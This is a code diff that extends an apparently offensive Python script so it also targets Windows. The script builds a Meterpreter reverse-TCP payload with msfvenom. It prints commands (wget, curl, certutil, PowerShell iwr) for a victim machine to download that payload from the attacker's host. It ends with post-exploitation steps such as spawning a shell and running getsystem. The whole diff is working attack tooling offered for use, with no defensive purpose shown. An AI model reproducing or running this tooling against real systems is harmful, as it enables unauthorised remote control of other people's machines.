@@ -98,7 +98,7 @@ else:
 # ---------- Outfile ----------
 outfile = input("outfile: ").strip()
 if outfile == "":
-    outfile = "meter.elf"
+    outfile = "meter.elf" if os_env == 0 else "meter.exe"
 outfile = os.path.basename(outfile)
 if not outfile:
     print("[!] Invalid outfile name.")
@@ -127,8 +127,24 @@ if os_env == 0:
         print("[!] msfvenom not found in PATH.")
         sys.exit(1)
 elif os_env == 1:
-    print("please wait for script update")
-    sys.exit(0)
+    PAYLOAD = "windows/x64/meterpreter/reverse_tcp"
+    cmd = [
+        "msfvenom",
+        "-p", PAYLOAD,
+        f"LHOST={lhost}",
+        f"LPORT={lport}",
+        "-f", "exe",
+        "-o", outfile,
+    ]
+    print(f"[*] Running: {' '.join(cmd)}")
+    try:
+        ret = subprocess.run(cmd, check=False)
+        if ret.returncode != 0:
+            print(f"[!] msfvenom exited with code {ret.returncode}")
+            sys.exit(1)
+    except FileNotFoundError:
+        print("[!] msfvenom not found in PATH.")
+        sys.exit(1)
 
 if not os.path.isfile(outfile):
     print(f"[!] Payload file '{outfile}' was not created. Aborting.")
@@ -142,9 +158,21 @@ if server_type != "":
 
 # ---------- Download commands ----------
 print("on target try:")
-download_cmd = f"wget http://{lhost}:{lport}/{outfile}"
-curl_cmd     = f"curl http://{lhost}:{lport}/{outfile} -o {outfile}"
-py_cmd       = f"python3 -c \"import urllib.request; urllib.request.urlretrieve('http://{lhost}:{lport}/{outfile}','{outfile}')\""
+if os_env == 0:
+    # Linux target
+    download_cmd = f"wget http://{lhost}:{lport}/{outfile}"
+    curl_cmd     = f"curl http://{lhost}:{lport}/{outfile} -o {outfile}"
+    py_cmd       = f"python3 -c \"import urllib.request; urllib.request.urlretrieve('http://{lhost}:{lport}/{outfile}','{outfile}')\""
+else:
+    # Windows target
+    download_cmd = (
+        f"certutil -urlcache -split -f http://{lhost}:{lport}/{outfile} {outfile}"
+    )
+    curl_cmd     = f"curl.exe -o {outfile} http://{lhost}:{lport}/{outfile}"
+    py_cmd       = (
+        f"powershell -c \"iwr http://{lhost}:{lport}/{outfile} -OutFile {outfile}\""
+    )
+
 print(f"1. {download_cmd}")
 print(f"2. {curl_cmd}")
 print(f"3. {py_cmd}")
@@ -234,7 +262,7 @@ while chosen_cmd is None:
     elif copy_choice == "3":
         chosen_cmd = py_cmd
     else:
-        print("[!] Invalid choice. Press enter for default (wget).")
+        print("[!] Invalid choice. Press enter for default.")
 
 copy_to_clipboard(chosen_cmd)
 print("chosen, now hit the target...")
@@ -294,8 +322,12 @@ print("[*] Starting msfconsole handler in this shell.")
 print("[*] After a session is caught inside msfconsole, run:")
 print("      sessions")
 print("      sessions -i <id>")
-print("      shell")
-print("      python3 -c 'import pty; pty.spawn(\"/bin/bash\")'")
+if os_env == 0:
+    print("      shell")
+    print("      python3 -c 'import pty; pty.spawn(\"/bin/bash\")'")
+else:
+    print("      shell")
+    print("      (Windows: use `upload` / `download` / `getsystem` from meterpreter prompt)")
 print("=" * 60)
 
 try:
